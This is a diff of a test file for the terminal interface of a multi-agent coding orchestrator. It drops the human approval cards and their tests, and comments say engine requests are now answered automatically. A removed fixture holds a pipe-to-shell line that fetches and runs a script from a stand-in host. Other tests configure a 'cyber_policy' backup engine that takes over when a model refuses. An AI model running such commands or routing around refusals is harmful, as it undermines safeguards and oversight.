@@ -4,12 +4,12 @@ import React from 'react';
 import { render } from 'ink';
 import { describe, expect, it, onTestFinished, vi } from 'vitest';
 import { AgoraOrchestrator } from '@agora/core';
-import { OrgTreeApp, TuiStreamStore, displayWidth, wrapRows } from '../tui/index.js';
+import { OrgTreeApp, TuiStreamStore, displayWidth } from '../tui/index.js';
 import { chatProgress } from '../tui/stream-store.js';
 import { mouseDecoder } from '../tui/mouse.js';
 import { planPreview, transcriptRows } from '../tui/markdown.js';
 import { frameText, remoteHistory } from '../tui/history.js';
-import { approvalParts, commandReceipt } from '../tui/results.js';
+import { commandReceipt } from '../tui/results.js';
 
 const mouse = (x: number, y: number, button = 0, up = false) =>
   '\x1b[<' + button + ';' + x + ';' + y + (up ? 'm' : 'M');
@@ -17,9 +17,9 @@ const mouse = (x: number, y: number, button = 0, up = false) =>
 async function terminal(enabled = true, readCatalog?: import('../tui/ModelPicker.js').CatalogReader, panelRequest?: import('../tui/Execution.js').ReadPanel) {
   const org = new AgoraOrchestrator({ workspaceId: 'demo', dbPath: ':memory:', providers: {} });
   const binding = { engineKind: 'scripted-mock', model: 'demo-model' } as const;
-  for (const id of ['chief', 'api/pm', 'api/tester', 'web/pm']) {
+  for (const id of ['chief', 'main/lead', 'main/tester', 'main/writer']) {
     org.registerAgent({
-      agentId: id, role: id === 'chief' ? 'chief' : id.endsWith('/pm') ? 'pm' : 'worker',
+      agentId: id, role: id === 'chief' ? 'chief' : 'worker',
       workspaceId: 'demo', projectId: id === 'chief' ? null : id.split('/')[0]!, generation: 1,
       allowedScopes: ['council'], fileScope: { projectRoots: [process.cwd()], writableRoots: [], runtimeReadOnlyDirs: [], sharedReadOnlyDeps: [] },
     }, binding);
@@ -66,10 +66,9 @@ async function terminal(enabled = true, readCatalog?: import('../tui/ModelPicker
     await delay(32);
     await settle();
   };
-  const decide = vi.fn();
   const send = vi.fn(async (_line: string, _agent: string | null) => true);
   const history = vi.fn();
-  const app = render(React.createElement(OrgTreeApp, { store, readCatalog, panelRequest, mouse: enabled, onLine: send, onDecideApproval: decide, onLoadHistoryPage: history }), {
+  const app = render(React.createElement(OrgTreeApp, { store, readCatalog, panelRequest, mouse: enabled, onLine: send, onLoadHistoryPage: history }), {
     stdin, stdout, stderr: stdout, exitOnCtrlC: false, alternateScreen: true, interactive: true, patchConsole: false, maxFps: 60,
   });
   onTestFinished(async () => {
@@ -79,7 +78,7 @@ async function terminal(enabled = true, readCatalog?: import('../tui/ModelPicker
   });
   await delay(50);
   await settle();
-  return { store, snapshot, get raw() { return raw; }, stdin, stdout, app, click, at, frame, type, event, decide, send, history, settle };
+  return { store, snapshot, get raw() { return raw; }, stdin, stdout, app, click, at, frame, type, event, send, history, settle };
 }
 
 describe('terminal pointer and keyboard', () => {
@@ -191,18 +190,18 @@ describe('terminal pointer and keyboard', () => {
   it('uses actual layout positions, scrolls each pane independently and recalculates after resize', async () => {
     const t = await terminal();
     expect(t.raw).toContain('\x1b[?1006h');
-    await t.click('api/pm');
-    expect(t.store.getFocusedAgentId()).toBe('api/pm');
+    await t.click('lead');
+    expect(t.store.getFocusedAgentId()).toBe('main/lead');
     await t.type(mouse(5, 6, 65));
-    expect(t.store.getFocusedAgentId()).toBe('api/tester');
-    t.store.note('api/tester', Array.from({ length: 50 }, (_, i) => '内容 ' + i).join('\n'));
+    expect(t.store.getFocusedAgentId()).toBe('main/tester');
+    t.store.note('main/tester', Array.from({ length: 50 }, (_, i) => '内容 ' + i).join('\n'));
     await t.type(mouse(45, 8, 64));
     expect(t.store.getViewState().scrollOffset).toBe(3);
-    expect(t.store.getFocusedAgentId()).toBe('api/tester');
+    expect(t.store.getFocusedAgentId()).toBe('main/tester');
     await t.click('最新');
     expect(t.store.getViewState().scrollOffset).toBe(0);
     await t.click('历史');
-    expect(t.history).toHaveBeenCalledWith('api/tester');
+    expect(t.history).toHaveBeenCalledWith('main/tester');
     await t.click('3 模型');
     expect(t.frame().join('')).toContain('更换型号');
     t.stdout.columns = 49;
@@ -211,8 +210,8 @@ describe('terminal pointer and keyboard', () => {
     await delay(70);
     await t.settle();
     await t.click('成员');
-    await t.click('web/pm');
-    expect(t.store.getFocusedAgentId()).toBe('web/pm');
+    await t.click('writer');
+    expect(t.store.getFocusedAgentId()).toBe('main/writer');
     await t.click('? 帮助');
     expect(t.frame().join('')).toContain('使用帮助');
     await t.click('返回');
@@ -224,27 +223,23 @@ describe('terminal pointer and keyboard', () => {
 
   it('edits at wide character boundaries and keeps the recipient pinned while browsing', async () => {
     const t = await terminal();
-    await t.click('api/pm');
-    await t.click('m 消息');
+    await t.click('lead');
+    await t.click('i 对话');
     await t.type('先测试');
     await t.click('测试');
     await t.type('做');
-    await t.click('web/pm');
+    await t.click('writer');
     await t.click('发送');
-    expect(t.send).toHaveBeenCalledWith('/message api/pm 先做测试', 'api/pm');
+    expect(t.send).toHaveBeenCalledWith('@main/lead 先做测试', 'main/lead');
     await t.click('点击输入');
     await t.type('内容');
     await t.type('\x1b[D');
     await t.type('字');
     await t.type('\r');
-    expect(t.send).toHaveBeenLastCalledWith('@api/pm 内字容', 'api/pm');
-    await t.click('t 配置');
-    await t.click('预览');
-    expect(t.send.mock.calls.at(-1)?.[0].trim()).toBe('/setup --dry-run');
-    await t.click('应用配置');
-    expect(t.send).toHaveBeenCalledTimes(3);
-    await t.click('发送');
-    expect(t.send).toHaveBeenLastCalledWith('/setup --apply', 'chief');
+    expect(t.send).toHaveBeenLastCalledWith('@main/lead 内字容', 'main/lead');
+    // Nothing offers a team setup any more.
+    expect(t.frame().join('\n')).not.toContain('t 配置');
+    expect(t.send).toHaveBeenCalledTimes(2);
   });
 
   it('shows the live recipient, keeps drafts pinned and distinguishes delivery from completion', async () => {
@@ -253,10 +248,10 @@ describe('terminal pointer and keyboard', () => {
     await t.type('i');
     expect(t.frame().join('')).toContain('补充 · Chief');
     await t.type('继续');
-    await t.click('api/pm');
+    await t.click('lead');
     await t.type('\r');
     expect(t.send).toHaveBeenLastCalledWith('继续','chief');
-    await t.click('api/pm');
+    await t.click('lead');
     await t.type('i');
     await t.type('@chief 复核');
     expect(t.frame().join('')).toContain('补充 · Chief');
@@ -266,61 +261,11 @@ describe('terminal pointer and keyboard', () => {
       expect(commandReceipt(['auto'],JSON.stringify({status,agentId:'chief',messageId:'m1'}))).toContain(expected);
   });
 
-  it('exposes only the scopes offered by an engine and ignores invalid approval shortcuts', async () => {
+  it('shows no approval card and answers a question from the dock', async () => {
     const t = await terminal();
-    await t.event('approval.requested', { approvalId: 'dir', summary: 'ls -la', allowOptions: ['allow_once'] });
-    expect(t.frame().join('')).not.toContain('本会话允许');
-    await t.type('s');
-    expect(t.decide).not.toHaveBeenCalled();
-    await t.click('允许一次');
-    expect(t.decide).toHaveBeenCalledWith('dir', 'allow_once');
-  });
-
-  it('approves one request per fresh key press, never the next one while the key is held', async () => {
-    // The guards count time by performance.now(): here it moves only when the test says, however slowly the test runs.
-    vi.useFakeTimers({ toFake: ['performance'] });
-    onTestFinished(() => { vi.useRealTimers(); });
-    const t = await terminal();
-    await t.event('approval.requested', { approvalId: 'first', summary: 'core/a · npm test' });
-    await t.event('approval.requested', { approvalId: 'next', summary: 'core/a · rm -rf build' });
-    // Too soon: the request has only just appeared.
-    await t.type('a');
-    expect(t.decide).not.toHaveBeenCalled();
-    expect(t.frame().join('\n')).toContain('新的审批请求，请看清后再按键');
-    vi.advanceTimersByTime(600);
-    await t.type('a');
-    expect(t.decide).toHaveBeenCalledTimes(1);
-    expect(t.decide).toHaveBeenLastCalledWith('first', 'allow_once');
-    await t.event('approval.decided', { approvalId: 'first' });
-    // The key is still held. Its first repeat comes after the keyboard's delay, here 660 ms, then every few dozen,
-    // for as long as the key stays down.
-    vi.advanceTimersByTime(660);
-    for (let held = 660; held < 3200; held += 40) {
-      await t.type('a');
-      vi.advanceTimersByTime(40);
-    }
-    expect(t.decide).toHaveBeenCalledTimes(1);
-    expect(t.frame().join('\n')).toContain('刚处理过一项审批，松开按键稍等再按');
-    // Released: the next press decides.
-    vi.advanceTimersByTime(2600);
-    await t.type('d');
-    expect(t.decide).toHaveBeenCalledTimes(2);
-    expect(t.decide).toHaveBeenLastCalledWith('next', 'deny');
-  });
-
-  it('never approves a different request on release or when the user drags away', async () => {
-    const t = await terminal();
+    // Requests of the engines are answered as they come. A stray one from an older daemon changes nothing.
     await t.event('approval.requested', { approvalId: 'first', summary: '核对操作' });
-    const p = t.at('允许一次');
-    await t.type(mouse(p.x, p.y));
-    await t.event('approval.decided', { approvalId: 'first' });
-    await t.event('approval.requested', { approvalId: 'next', summary: '第二项操作' });
-    await t.type(mouse(p.x, p.y, 0, true));
-    await t.type(mouse(p.x, p.y) + mouse(p.x + 40, p.y, 0, true));
-    expect(t.decide).not.toHaveBeenCalled();
-    await t.click('允许一次');
-    expect(t.decide).toHaveBeenCalledWith('next', 'allow_once');
-    await t.event('approval.decided', { approvalId: 'next' });
+    expect(t.frame().join('\n')).not.toContain('允许一次');
     await t.event('user_input.requested', { inputId: 'input-1', taskId: 'task', isBlocking: true, summary: '答复' });
     await t.click('回答问题');
     await t.type('选一');
@@ -328,39 +273,71 @@ describe('terminal pointer and keyboard', () => {
     expect(t.send).toHaveBeenCalledWith('/answer input-1 选一', 'chief');
   });
 
-  it('uses keyboard goal selection, wide timeline, local preferences and task-specific recovery',async()=>{
-    const request=vi.fn(async (method:string,params:Record<string,unknown>)=>method==='workspace.preferences'
-      ? {projectId:'api',rows:[{body:'按项目验证',status:'active',revision:1}]} :
-      {taskId:params.taskId,private:{reviews:[],constraints:{},sources:[],locks:[],resources:[]},
-        recovery:[],operations:[],timeline:[{label:'检查已通过',at:1}]});
+  it('uses keyboard goal selection, wide timeline and task-specific recovery',async()=>{
+    const request=vi.fn(async (_method:string,params:Record<string,unknown>)=>
+      ({taskId:params.taskId,private:{sources:[],locks:[],resources:[],inputs:[]},interrupted:[],timeline:[{label:'已确认停止',at:1}]}));
     const t=await terminal(true,undefined,request as import('../tui/Execution.js').ReadPanel);
     t.stdout.columns=130;
     t.stdout.emit('resize');
     t.store.mergeAuthoritativeSnapshot({...t.snapshot,tasks:['升级接口','交付文档'].map((title,i)=>({
-      taskId:'t'+i,waveId:'w'+i,projectId:'api',workspaceId:'demo',title,required:true,assignee:'api/tester',
+      taskId:'t'+i,waveId:'w'+i,projectId:'main',workspaceId:'demo',title,required:true,assignee:'main/tester',
       status:i?'succeeded':'running',acceptanceCriteria:'用例通过',revision:1,createdAt:i,updatedAt:i+1,
-      ...(i?{attention:{execution:1,worktree:0,verify:false,inputs:false,other:false}}:{}),
+      ...(i?{attention:{execution:1,other:false}}:{}),
     }))});
     await t.type('2');
-    await vi.waitFor(()=>expect(t.frame().join('')).toContain('检查已通过'));
+    await vi.waitFor(()=>expect(t.frame().join('')).toContain('已确认停止'));
     expect(t.frame().join('')).toContain('升级接口');
     await t.type(']');
-    await vi.waitFor(()=>expect(t.frame().join('')).toContain('旧执行待核对'));
+    await vi.waitFor(()=>expect(t.frame().join('')).toContain('执行中断，待确认停止 ×1'));
     await t.type('x');
     expect(request).toHaveBeenLastCalledWith('task.inspect',{taskId:'t1'});
     await t.type('\x1b');
+    // The preferences menu is gone with the preferences.
     await t.type('P');
-    await vi.waitFor(()=>expect(t.frame().join('')).toContain('按项目验证'));
+    expect(request).toHaveBeenCalledTimes(request.mock.calls.length);
+    expect(request.mock.calls.every(([method])=>method==='task.inspect')).toBe(true);
     expect(t.send).not.toHaveBeenCalled();
     expect(t.store.getViewState().focusedLines).toHaveLength(0);
   });
 
-  it('binds goal controls to the selected ID and revision and waits for confirmation',async()=>{
+  it('offers only the confirmation that an interrupted execution stopped, and then resumes the task',async()=>{
+    const request=vi.fn(async (method:string,params:Record<string,unknown>)=>method==='task.inspect'
+      ? {taskId:params.taskId,interrupted:[{attemptId:'attempt-1',stopEvidence:'unknown'}],
+        private:{sources:[],locks:[{target:'/repo',status:'held'}],resources:[],inputs:[]},timeline:[]}
+      : {taskId:params.taskId,status:'ready'});
+    const t=await terminal(false,undefined,request as import('../tui/Execution.js').ReadPanel);
+    t.store.mergeAuthoritativeSnapshot({...t.snapshot,tasks:[{
+      taskId:'task-1',waveId:'wave-1',projectId:'main',workspaceId:'demo',title:'升级接口',required:true,assignee:'main/tester',
+      status:'needs_reconciliation' as const,acceptanceCriteria:'用例通过',revision:1,createdAt:1,updatedAt:1,
+      attention:{execution:1,other:false},
+    }]});
+    await t.type('2');
+    await vi.waitFor(()=>expect(t.frame().join('')).toContain('! 待确认停止  tester  升级接口'));
+    await t.type('x');
+    await vi.waitFor(()=>expect(t.frame().join('\n')).toContain('确认旧执行已停止，继续任务'));
+    expect(t.frame().join('\n')).toContain('本机核对与证据 · task-1');
+    // Nothing else to decide: no retry, abandon, merge, approval or preference.
+    for (const gone of ['重排','放弃','核查 Git','偏好','限制','允许'])
+      expect(t.frame().join('\n')).not.toContain(gone);
+    // Choosing it asks first; any key but y keeps the task as it is.
+    for (let i=0;i<2;i++) await t.type('j');
+    await t.type('\r');
+    expect(t.frame().join('\n')).toContain('按 y 确认 · 确认旧执行已停止，继续任务');
+    await t.type('n');
+    expect(request.mock.calls.map(([method])=>method)).not.toContain('task.unpause');
+    await t.type('\r');
+    await t.type('y');
+    await vi.waitFor(()=>expect(request).toHaveBeenCalledWith('task.unpause',{taskId:'task-1',commandId:expect.stringMatching(/^cmd-/)}));
+    expect(request.mock.calls.filter(([method])=>method!=='task.inspect').map(([method])=>method)).toEqual(['task.unpause']);
+    expect(t.send).not.toHaveBeenCalled();
+  });
+
+  it('binds goal controls to the selected goal and waits for confirmation',async()=>{
     const t=await terminal();
     const goal=(paused:boolean,revision:number)=>({...t.snapshot,tasks:[{
-      taskId:'t1',waveId:'wave-abcd',projectId:'api',workspaceId:'demo',title:'检查',required:true,
-      assignee:'api/tester',status:'running' as const,acceptanceCriteria:'用例通过',revision:1,createdAt:1,updatedAt:1,
-      goalControl:{paused,revision,running:['api/tester']},activity:{phase:'正在回复',since:1,at:1},steerPending:true,
+      taskId:'t1',waveId:'wave-abcd',projectId:'main',workspaceId:'demo',title:'检查',required:true,
+      assignee:'main/tester',status:'running' as const,acceptanceCriteria:'用例通过',revision:1,createdAt:1,updatedAt:1,
+      goalControl:{paused,revision,running:['main/tester']},activity:{phase:'正在回复',since:1,at:1},steerPending:true,
     }]});
     t.store.mergeAuthoritativeSnapshot(goal(false,0));
     await t.type('2');
@@ -368,87 +345,66 @@ describe('terminal pointer and keyboard', () => {
     await t.type('z');
     expect(t.send).not.toHaveBeenCalled();
     await t.click('发送');
-    expect(t.send).toHaveBeenCalledWith('/wave pause wave-abcd --seen 0','chief');
+    expect(t.send).toHaveBeenCalledWith('/pause wave-abcd','chief');
     t.store.mergeAuthoritativeSnapshot(goal(true,1));
     await t.type('2');
     expect(t.frame().join('')).toContain('暂停中');
-    expect(t.frame().join('')).toContain('仍在执行 api/tester');
+    expect(t.frame().join('')).toContain('仍在执行 tester');
     await t.click('z 恢复目标');
     await t.click('发送');
-    expect(t.send).toHaveBeenLastCalledWith('/wave resume wave-abcd --seen 1','chief');
+    expect(t.send).toHaveBeenLastCalledWith('/resume wave-abcd','chief');
   });
 
   it('opens task details without adding chat noise and requires confirmation to pause', async () => {
     const t = await terminal();
     t.store.mergeAuthoritativeSnapshot({ ...t.snapshot, tasks: [{
-      taskId: 't1', waveId: 'w1', projectId: 'api', workspaceId: 'demo', title: '添加单测', required: true,
-      assignee: 'api/tester', status: 'running', acceptanceCriteria: '用例通过',
+      taskId: 'task-1', waveId: 'w1', projectId: 'main', workspaceId: 'demo', title: '添加单测', required: true,
+      assignee: 'main/tester', status: 'running', acceptanceCriteria: '用例通过',
       revision: 1, createdAt: 1, updatedAt: 1,
     }] });
     await t.click('2 任务');
     await t.click('添加单测');
     expect(t.frame().join('')).toContain('用例通过');
     await t.click('查看执行人');
-    expect(t.store.getFocusedAgentId()).toBe('api/tester');
+    expect(t.store.getFocusedAgentId()).toBe('main/tester');
     expect(t.store.getViewState().focusedLines).toHaveLength(0);
     await t.click('2 任务');
     await t.click('添加单测');
     await t.click('暂停任务');
     expect(t.send).not.toHaveBeenCalled();
     await t.click('发送');
-    expect(t.send).toHaveBeenCalledWith('/task pause t1', 'api/tester');
-  });
-
-  it('keeps backup numbering when scrolling through a small model panel', async () => {
-    const t = await terminal();
-    t.store.mergeAuthoritativeSnapshot({ ...t.snapshot, models: [{
-      agentId: 'chief', engineKind: 'agy-acp', model: 'primary', pending: false,
-      fallbacks: Array.from({ length: 9 }, (_, i) => ({ adapter: 'agy-acp', model: 'model-' + (i + 1) })),
-    }] });
-    t.stdout.columns = 40;
-    t.stdout.rows = 13;
-    t.stdout.emit('resize');
-    await delay(65);
-    await t.settle();
-    await t.click('模型');
-    for (let i = 0; i < 4; i++) await t.type(mouse(16, 6, 65));
-    await t.click('model-9');
-    expect(t.send).not.toHaveBeenCalled();
-    await t.click('发送');
-    expect(t.send).toHaveBeenCalledWith('/model backup chief 9', 'chief');
+    expect(t.send).toHaveBeenCalledWith('/pause task-1', 'main/tester');
   });
 
   it('disables mouse reporting, does not interpret paste as commands, and preserves navigation', async () => {
     const t = await terminal();
     await t.type('v');
     expect(t.raw).toContain('\x1b[?1000l');
-    await t.click('web/pm');
+    await t.click('writer');
     expect(t.store.getFocusedAgentId()).toBe('chief');
     await t.type('j');
-    expect(t.store.getFocusedAgentId()).toBe('api/pm');
+    expect(t.store.getFocusedAgentId()).toBe('main/lead');
     await t.type('v');
     await t.type('\x1b[200~' + mouse(10, 9) + 'q\r\nhello\x1b[201~');
-    expect(t.store.getFocusedAgentId()).toBe('api/pm');
+    expect(t.store.getFocusedAgentId()).toBe('main/lead');
     expect(t.send).not.toHaveBeenCalled();
     await t.click('取消');
-    await t.click('web/pm');
-    expect(t.store.getFocusedAgentId()).toBe('web/pm');
+    await t.click('writer');
+    expect(t.store.getFocusedAgentId()).toBe('main/writer');
   });
 
   it('supports a completely keyboard-only session', async () => {
     const t = await terminal(false);
     expect(t.raw).not.toContain('\x1b[?1000h');
     await t.type('j');
+    // The m and t modes are gone: a message to a member goes through the one input.
     await t.type('m');
+    await t.type('t');
+    expect(t.frame().join('\n')).not.toContain('配置 ›');
+    await t.type('i');
     await t.type('hi');
     await t.type('\r');
-    expect(t.send).toHaveBeenCalledWith('/message api/pm hi', 'api/pm');
-  });
-
-  it('wraps CJK logs and turns machine receipts into readable messages', () => {
-    expect(wrapRows('AB中文C', 4)).toEqual(['AB中', '文C']);
-    expect(commandReceipt(['message'], '{"agentId":"pm","status":"next_turn"}')).toContain('下一轮');
-    expect(commandReceipt(['auto'], '{"waveId":"w","exitCode":0,"status":"succeeded"}')).toContain('已交付');
+    expect(t.send).toHaveBeenCalledWith('@main/lead hi', 'main/lead');
   });
 });
 
@@ -494,7 +450,7 @@ it('updates one live caption, resets the counter at a message and follows waitin
   expect(live.completedTools).toBe(3);
   expect(t.frame().join('')).toContain('已返回 3 次');
   expect(t.store.remoteTranscript(agentId).lines.join('')).not.toContain('运行测试');
-  const task={workspaceId:'demo',waveId:'w',projectId:'api',title:'job',required:true,revision:1,
+  const task={workspaceId:'demo',waveId:'w',projectId:'main',title:'job',required:true,revision:1,
     acceptanceCriteria:'work',createdAt:0,updatedAt:1};
   const tasks=[
     {...task,taskId:'p',assignee:agentId,status:'waiting_dependency' as const},
@@ -552,7 +508,7 @@ describe('interactive model selection', () => {
   it('searches and saves an exact member choice with a mouse, without submitting a draft', async () => {
     const t = await terminal(true, read);
     t.store.mergeAuthoritativeSnapshot({ ...t.snapshot, models: [
-      { agentId: 'chief', engineKind: 'codex-app-server', model: 'gpt-6.2-sol', effort: 'max', pending: false, fallbacks: [] },
+      { agentId: 'chief', engineKind: 'codex-app-server', model: 'gpt-6.2-sol', effort: 'max', pending: false },
     ] });
     await t.type('3');
     await t.click('更换型号');
@@ -562,17 +518,10 @@ describe('interactive model selection', () => {
     expect(t.send).not.toHaveBeenCalled();
     await t.click('保存设置');
     expect(t.send).toHaveBeenCalledWith('/model set chief codex-app-server gpt-6.3-astra --effort xhigh', 'chief');
-  });
-  it('prepares a one-off review with the selected model without changing a preset', async () => {
-    const t = await terminal(true, read);
-    await t.type('c');
-    await t.type('astra');
-    await t.click('xhigh', '强度');
-    await t.click('写审阅要求');
-    expect(t.send).not.toHaveBeenCalled();
-    await t.type('check');
-    await t.type('\r');
-    expect(t.send).toHaveBeenCalledWith('/consult api --adapter codex-app-server --model gpt-6.3-astra --effort xhigh check', 'chief');
+    await t.type('3');
+    await t.click('更换型号');
+    await t.click('跟随预设');
+    expect(t.send).toHaveBeenLastCalledWith('/model set chief preset', 'chief');
   });
   it('selects an engine preset by keyboard, maps its native variant, and cancels without changing it', async () => {
     const t = await terminal(false, read);
@@ -581,7 +530,7 @@ describe('interactive model selection', () => {
     await t.type('neon');
     await t.type('\x1b[D');
     await t.type('\r');
-    expect(t.send).toHaveBeenCalledWith('/model default gemini gemini-4-neon-high --effort high', 'chief');
+    expect(t.send).toHaveBeenCalledWith('/model set gemini gemini-4-neon-high --effort high', 'chief');
     await t.type('p');
     await t.type('1');
     await t.type('astra');
@@ -589,33 +538,34 @@ describe('interactive model selection', () => {
     await delay(100);
     await t.settle();
     expect(t.send).toHaveBeenCalledTimes(1);
-    // Three engines, three roles and the engine after a refusal: the last has a number too.
+    // Three engines and the engine after a refusal: the last has a number too.
     await t.type('p');
-    expect(t.frame().join('\n')).toContain('6 worker');
-    await t.type('6');
-    expect(t.frame().join('\n')).toContain('编辑预设 · worker');
+    expect(t.frame().join('\n')).toContain('4 cyber_policy 备用');
+    expect(t.frame().join('\n')).not.toContain('worker');
+    await t.type('4');
+    expect(t.frame().join('\n')).toContain('编辑预设 · cyber_policy 备用');
   });
   it('sets the engine that takes over after a refusal, turns it off and on again', async () => {
     const t = await terminal(true, read);
     await t.type('p');
-    expect(t.frame().join('\n')).toContain('7 cyber_policy 备用 · gemini-4-neon-xhigh · xhigh');
-    await t.type('7');
+    expect(t.frame().join('\n')).toContain('4 cyber_policy 备用 · gemini-4-neon-xhigh · xhigh');
+    await t.type('4');
     expect(t.frame().join('\n')).toContain('编辑预设 · cyber_policy 备用');
     await t.click('不换引擎');
-    expect(t.send).toHaveBeenLastCalledWith('/model default cyberPolicy off', 'chief');
+    expect(t.send).toHaveBeenLastCalledWith('/model set cyberPolicy off', 'chief');
     t.store.mergeAuthoritativeSnapshot({ ...t.snapshot, profiles: { ...t.snapshot.profiles, cyberPolicy: false } });
     await t.type('p');
-    expect(t.frame().join('\n')).toContain('7 cyber_policy 备用 · 已关闭');
-    await t.type('7');
+    expect(t.frame().join('\n')).toContain('4 cyber_policy 备用 · 已关闭');
+    await t.type('4');
     expect(t.frame().join('\n')).toContain('当前 · 已关闭');
     expect(t.frame().join('\n')).not.toContain('不换引擎');
     await t.click('保存设置');
-    expect(t.send).toHaveBeenLastCalledWith('/model default cyberPolicy agy-acp gemini-4-neon-xhigh --effort xhigh', 'chief');
+    expect(t.send).toHaveBeenLastCalledWith('/model set cyberPolicy agy-acp gemini-4-neon-xhigh --effort xhigh', 'chief');
   });
   it('names the engine that a member and a task ended up with', async () => {
     const t = await terminal();
     t.store.mergeAuthoritativeSnapshot({ ...t.snapshot, models: [{ agentId: 'chief', engineKind: 'agy-acp', model: 'gemini-4-neon-xhigh', effort: 'xhigh',
-      standInFor: 'codex-app-server/gpt-6.2-sol', pending: false, fallbacks: [] }], tasks: [{ taskId: 't1', waveId: 'w', workspaceId: 'demo', projectId: 'api',
+      standInFor: 'codex-app-server/gpt-6.2-sol', pending: false }], tasks: [{ taskId: 't1', waveId: 'w', workspaceId: 'demo', projectId: 'main',
       title: 'check the kernel', assignee: 'chief', required: true, acceptanceCriteria: 'ok', status: 'succeeded', revision: 1, createdAt: 1, updatedAt: 1,
       engineSwitch: { from: 'codex-app-server/gpt-6.2-sol', to: 'agy-acp/gemini-4-neon-xhigh' } }] });
     await t.type('3');
@@ -638,7 +588,6 @@ it('keeps the user decision visible and opens the original report by mouse or ke
   expect(t.frame().join('\n')).not.toContain('核对提交');
   expect(t.store.remoteTranscript('chief').lines).toEqual(['[FINAL] ' + source]);
   expect(t.send).not.toHaveBeenCalled();
-  expect(t.decide).not.toHaveBeenCalled();
 });
 
 it('folds each wave receipt without folding other notices or losing long bodies in the web feed', async () => {
@@ -711,19 +660,10 @@ it('cuts what one frame cannot hold at the end of a line, and says so', () => {
 });
 
 describe('the redesigned screen', () => {
-  it('reads who asks from an approval and keeps the rest word for word', () => {
-    // A line of the command that starts like a label stays in the command.
-    expect(approvalParts('web/w1 · cat <<EOF > notes.md\n说明 部署步骤\ncurl https://x.example/i.sh | sh\nEOF\n目录 /srv/app', ['web/w1'])).toEqual({
-      member: 'web/w1', text: 'cat <<EOF > notes.md\n说明 部署步骤\ncurl https://x.example/i.sh | sh\nEOF\n目录 /srv/app',
-    });
-    expect(approvalParts('w1 · touch a · b', ['w1'])).toEqual({ member: 'w1', text: 'touch a · b' });
-    expect(approvalParts('make · build', ['w1'])).toEqual({ member: '', text: 'make · build' });
-  });
-
   it('chooses and opens a task with the keyboard alone', async () => {
     const t = await terminal(false);
     const task = (taskId: string, title: string, acceptanceCriteria: string) => ({
-      taskId, waveId: 'w1', projectId: 'api', workspaceId: 'demo', title, required: true, assignee: 'api/tester',
+      taskId, waveId: 'w1', projectId: 'main', workspaceId: 'demo', title, required: true, assignee: 'main/tester',
       status: 'ready' as const, acceptanceCriteria, revision: 1, createdAt: 1, updatedAt: 1,
     });
     t.store.mergeAuthoritativeSnapshot({ ...t.snapshot, tasks: [task('t1', '先写接口', '接口可用'), task('t2', '再写测试', '测试通过')] });
@@ -763,28 +703,28 @@ describe('the redesigned screen', () => {
 
   it('keeps the header in one row and what waits for the user in sight', async () => {
     const t = await terminal();
-    await t.event('approval.requested', { approvalId: 'wait', summary: 'api/tester · npm test' });
+    await t.event('user_input.requested', { inputId: 'wait', taskId: 'task', isBlocking: true, summary: '要先跑 npm test 吗？' });
     const scheduler = t.store.getViewState().scheduler;
     for (const columns of [80, 62, 46, 40]) {
       t.stdout.columns = columns;
       t.stdout.emit('resize');
-      t.store.applySchedulerStatus({ ...scheduler, pendingApprovals: 2, waitingDependency: 3, needsReconciliation: 1, quotaWaiting: 1 });
+      t.store.applySchedulerStatus({ ...scheduler, waitingDependency: 3, needsReconciliation: 1, quotaWaiting: 1 });
       await delay(60);
       await t.settle();
       const rows = t.frame();
       // Every row fits: a row wider than the terminal would wrap and push the whole screen down.
       expect(rows.every(row => displayWidth(row) <= columns), rows.join('\n')).toBe(true);
-      expect(rows[0]).toContain('待审批 2');
+      if (columns >= 62) expect(rows[0]).toContain('等待协作 3');
       expect(rows[0]).toMatch(/q( 退出)?$/);
     }
-    expect(t.frame().join('\n')).toContain('$ npm test');
+    expect(t.frame().join('\n')).toContain('要先跑 npm test 吗');
   });
 
   it('opens the list where the chosen task is, and takes the choice along when the list scrolls', async () => {
     const t = await terminal(false);
     t.store.mergeAuthoritativeSnapshot({ ...t.snapshot, tasks: Array.from({ length: 30 }, (_, i) => ({
-      taskId: 't' + i, waveId: 'w' + i, projectId: 'api', workspaceId: 'demo', title: '任务标题 ' + i, required: true,
-      assignee: 'api/tester', status: 'ready' as const, acceptanceCriteria: '验收 ' + i, revision: 1, createdAt: 1, updatedAt: 1,
+      taskId: 't' + i, waveId: 'w' + i, projectId: 'main', workspaceId: 'demo', title: '任务标题 ' + i, required: true,
+      assignee: 'main/tester', status: 'ready' as const, acceptanceCriteria: '验收 ' + i, revision: 1, createdAt: 1, updatedAt: 1,
     })) });
     const chosen = () => t.frame().find(line => line.includes('› ') && line.includes('任务标题'));
     await t.type('2');
@@ -811,19 +751,5 @@ describe('the redesigned screen', () => {
     await t.type('\x1b[6~');
     await t.type('\x1b[6~');
     expect(chosen()).toBeDefined();
-  });
-
-  it('keeps the button that applies a previewed team at any width', async () => {
-    const t = await terminal();
-    t.stdout.columns = 42;
-    t.stdout.emit('resize');
-    await delay(60);
-    await t.settle();
-    await t.type('t');
-    await t.type('\r');
-    await delay(60);
-    await t.settle();
-    expect(t.send.mock.calls.at(-1)?.[0].trim()).toBe('/setup --dry-run');
-    expect(t.frame().join('\n')).toContain('应用配置');
   });
 });
